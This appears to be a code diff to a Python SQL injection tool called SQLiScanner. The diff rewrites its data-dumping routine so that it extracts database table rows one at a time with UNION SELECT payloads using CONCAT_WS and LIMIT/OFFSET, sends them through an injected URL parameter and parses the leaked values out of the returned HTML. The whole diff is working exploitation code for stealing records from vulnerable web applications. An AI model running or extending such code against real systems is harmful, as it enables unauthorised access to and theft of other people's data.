@@ -527,45 +527,45 @@ class SQLiScanner:
             table_encoded = table.replace("'", "\\'") 
             
             for prefix in prefixes:
-                payload_parts = ['NULL'] * col_count
-                # Use CONCAT_WS with unique separator for each row
-                concat_cols = ','.join([f"IFNULL(CAST({col} AS CHAR),'NULL')" for col in cols_to_dump])
-                payload_parts[0] = f"GROUP_CONCAT(CONCAT_WS('###',{concat_cols}) SEPARATOR '|||')"
-                payload_str = ','.join(payload_parts)
-                
-                payload = f"{prefix} UNION SELECT {payload_str} FROM {db_encoded}.{table_encoded} LIMIT 10"
-                test_url = self._inject_payload(url, param_name, payload)
-                response = self.session.get(test_url, timeout=self.timeout)
-                
-                if response.status_code == 200:
-                    if '|||' in response.text:
-                        # Split by row separator
-                        rows = response.text.split('|||')
+                # Extract rows one by one with LIMIT/OFFSET
+                for offset in range(0, 10):
+                    payload_parts = ['NULL'] * col_count
+                    # CONCAT columns with separator
+                    concat_cols = ','.join([f"IFNULL(CAST({col} AS CHAR),'NULL')" for col in cols_to_dump])
+                    payload_parts[0] = f"CONCAT_WS('###',{concat_cols})"
+                    payload_str = ','.join(payload_parts)
+                    
+                    payload = f"{prefix} UNION SELECT {payload_str} FROM {db_encoded}.{table_encoded} LIMIT 1 OFFSET {offset}"
+                    test_url = self._inject_payload(url, param_name, payload)
+                    
+                    try:
+                        response = self.session.get(test_url, timeout=self.timeout)
                         
-                        for row_text in rows:
+                        if response.status_code == 200 and len(response.content) > 1000:
                             # Remove HTML tags
-                            clean = re.sub(r'<[^>]+>', '', row_text)
+                            clean = re.sub(r'<[^>]+>', '', response.text)
                             
-                            # Look for our column separator
+                            # Look for our separator
                             if '###' in clean:
                                 values = clean.split('###')
                                 if len(values) >= len(cols_to_dump):
                                     row = {}
                                     for i, col_name in enumerate(cols_to_dump):
                                         if i < len(values):
-                                            # Clean value
                                             val = values[i].strip()
                                             if val and val != 'NULL' and len(val) > 0:
                                                 row[col_name] = val
                                     
-                                    if row and len(row) >= 2:  # At least 2 columns with data
+                                    if row and len(row) >= 1:
                                         data.append(row)
-                                        if len(data) >= 10:
-                                            break
-                        
-                        if data:
-                            logger.info(f"    [+] Dumped {len(data)} rows from '{database}.{table}'")
+                                        logger.info(f"    [+] Extracted row {offset+1}")
+                        else:
                             break
+                    except:
+                        break
+                
+                if data:
+                    break
             
             return data
         except Exception as e:
